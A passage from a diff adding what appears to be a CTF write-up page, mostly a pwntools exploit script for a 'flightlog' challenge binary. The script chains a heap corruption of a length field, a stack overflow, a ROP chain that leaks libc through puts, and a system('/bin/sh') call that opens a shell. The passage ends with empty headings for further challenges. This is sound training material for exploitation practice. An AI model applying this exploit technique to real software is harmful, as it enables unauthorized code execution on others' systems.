+<span id="cb3-69"><a href="#cb3-69" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;flightlog &gt;&gt;&quot;</span>)</span>
+<span id="cb3-70"><a href="#cb3-70" aria-hidden="true" tabindex="-1"></a>    sl(p,value)</span>
+<span id="cb3-71"><a href="#cb3-71" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-72"><a href="#cb3-72" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> exploit(p,e,r,l):</span>
+<span id="cb3-73"><a href="#cb3-73" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-74"><a href="#cb3-74" aria-hidden="true" tabindex="-1"></a>    create(p,<span class="bn">0x428</span>,<span class="st">b&quot;A&quot;</span>,<span class="st">b&quot;no&quot;</span>)</span>
+<span id="cb3-75"><a href="#cb3-75" aria-hidden="true" tabindex="-1"></a>    create(p,<span class="bn">0x18</span>,<span class="st">b&quot;G&quot;</span>,<span class="st">b&quot;no&quot;</span>) <span class="co"># Guard Chunk</span></span>
+<span id="cb3-76"><a href="#cb3-76" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-77"><a href="#cb3-77" aria-hidden="true" tabindex="-1"></a>    create(p,<span class="bn">0x418</span>,<span class="st">b&quot;B&quot;</span>,<span class="st">b&quot;no&quot;</span>) </span>
+<span id="cb3-78"><a href="#cb3-78" aria-hidden="true" tabindex="-1"></a>    create(p,<span class="bn">0x18</span>,<span class="st">b&quot;G&quot;</span>,<span class="st">b&quot;no&quot;</span>)</span>
+<span id="cb3-79"><a href="#cb3-79" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-80"><a href="#cb3-80" aria-hidden="true" tabindex="-1"></a>    delete(p,<span class="dv">0</span>)</span>
+<span id="cb3-81"><a href="#cb3-81" aria-hidden="true" tabindex="-1"></a>    create(p,<span class="bn">0x438</span>,<span class="st">b&quot;C&quot;</span>,<span class="st">b&quot;no&quot;</span>)</span>
+<span id="cb3-82"><a href="#cb3-82" aria-hidden="true" tabindex="-1"></a>    delete(p,<span class="dv">2</span>)</span>
+<span id="cb3-83"><a href="#cb3-83" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-84"><a href="#cb3-84" aria-hidden="true" tabindex="-1"></a>    edit(p,<span class="dv">0</span>,p64(e.sym[<span class="st">&quot;loglen&quot;</span>] <span class="op">-</span> <span class="bn">0x20</span>))</span>
+<span id="cb3-85"><a href="#cb3-85" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-86"><a href="#cb3-86" aria-hidden="true" tabindex="-1"></a>    create(p,<span class="bn">0x458</span>,<span class="st">b&quot;D&quot;</span>,<span class="st">b&quot;no&quot;</span>)</span>
+<span id="cb3-87"><a href="#cb3-87" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-88"><a href="#cb3-88" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb3-89"><a href="#cb3-89" aria-hidden="true" tabindex="-1"></a>    pop_rdi <span class="op">=</span> r.find_gadget([<span class="st">&quot;pop rdi&quot;</span>, <span class="st">&quot;ret&quot;</span>])[<span class="dv">0</span>]</span>
+<span id="cb3-90"><a href="#cb3-90" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-91"><a href="#cb3-91" aria-hidden="true" tabindex="-1"></a>    pad <span class="op">=</span> <span class="st">b&quot;A&quot;</span> <span class="op">*</span> <span class="dv">280</span></span>
+<span id="cb3-92"><a href="#cb3-92" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">=</span> p64(pop_rdi)</span>
+<span id="cb3-93"><a href="#cb3-93" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">+=</span> p64(e.got[<span class="st">&quot;puts&quot;</span>]) <span class="op">+</span> p64(e.plt[<span class="st">&quot;puts&quot;</span>])</span>
+<span id="cb3-94"><a href="#cb3-94" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">+=</span> p64(e.sym[<span class="st">&quot;main&quot;</span>])</span>
+<span id="cb3-95"><a href="#cb3-95" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb3-96"><a href="#cb3-96" aria-hidden="true" tabindex="-1"></a>    create_flightlog(p,pad<span class="op">+</span>chain)</span>
+<span id="cb3-97"><a href="#cb3-97" aria-hidden="true" tabindex="-1"></a>    exit_prog(p)</span>
+<span id="cb3-98"><a href="#cb3-98" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-99"><a href="#cb3-99" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;Have a nice day!&quot;</span>)</span>
+<span id="cb3-100"><a href="#cb3-100" aria-hidden="true" tabindex="-1"></a>    rl(p)</span>
+<span id="cb3-101"><a href="#cb3-101" aria-hidden="true" tabindex="-1"></a>    l.address <span class="op">=</span> u64(p.recv(<span class="dv">6</span>).ljust(<span class="dv">8</span>,<span class="st">b&quot;</span><span class="ch">\x00</span><span class="st">&quot;</span>)) <span class="op">-</span> l.sym[<span class="st">&quot;puts&quot;</span>]</span>
+<span id="cb3-102"><a href="#cb3-102" aria-hidden="true" tabindex="-1"></a>    log.info(<span class="ss">f&quot;Leaked libc base </span><span class="sc">{</span><span class="bu">hex</span>(l.address)<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb3-103"><a href="#cb3-103" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-104"><a href="#cb3-104" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">=</span> p64(pop_rdi<span class="op">+</span><span class="dv">1</span>) <span class="op">+</span> p64(pop_rdi) <span class="op">+</span> p64(<span class="bu">next</span>(l.search(<span class="st">b&quot;/bin/sh</span><span class="ch">\x00</span><span class="st">&quot;</span>)))</span>
+<span id="cb3-105"><a href="#cb3-105" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">+=</span> p64(l.sym[<span class="st">&quot;system&quot;</span>])</span>
+<span id="cb3-106"><a href="#cb3-106" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-107"><a href="#cb3-107" aria-hidden="true" tabindex="-1"></a>    create_flightlog(p,pad<span class="op">+</span>chain)</span>
+<span id="cb3-108"><a href="#cb3-108" aria-hidden="true" tabindex="-1"></a>    exit_prog(p)</span>
+<span id="cb3-109"><a href="#cb3-109" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-110"><a href="#cb3-110" aria-hidden="true" tabindex="-1"></a> </span>
+<span id="cb3-111"><a href="#cb3-111" aria-hidden="true" tabindex="-1"></a>    p.interactive()</span>
+<span id="cb3-112"><a href="#cb3-112" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb3-113"><a href="#cb3-113" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-114"><a href="#cb3-114" aria-hidden="true" tabindex="-1"></a><span class="cf">if</span> <span class="va">__name__</span><span class="op">==</span><span class="st">&quot;__main__&quot;</span>:</span>
+<span id="cb3-115"><a href="#cb3-115" aria-hidden="true" tabindex="-1"></a>    <span class="bu">file</span> <span class="op">=</span> args.BIN</span>
+<span id="cb3-116"><a href="#cb3-116" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-117"><a href="#cb3-117" aria-hidden="true" tabindex="-1"></a>    p <span class="op">=</span> start(<span class="bu">file</span>)</span>
+<span id="cb3-118"><a href="#cb3-118" aria-hidden="true" tabindex="-1"></a>    e <span class="op">=</span> context.binary <span class="op">=</span> ELF(<span class="bu">file</span>)</span>
+<span id="cb3-119"><a href="#cb3-119" aria-hidden="true" tabindex="-1"></a>    r <span class="op">=</span> ROP(e)</span>
+<span id="cb3-120"><a href="#cb3-120" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb3-121"><a href="#cb3-121" aria-hidden="true" tabindex="-1"></a>    l <span class="op">=</span> ELF(<span class="st">&quot;./libc.so.6&quot;</span>)</span>
+<span id="cb3-122"><a href="#cb3-122" aria-hidden="true" tabindex="-1"></a>    exploit(p,e,r,l)</span></code></pre></div>
+<h2 id="sanitizer">Sanitizer</h2>
+<h2 id="dirty-fetch">Dirty Fetch</h2>
+<h2 id="baby-xss">Baby xss</h2>
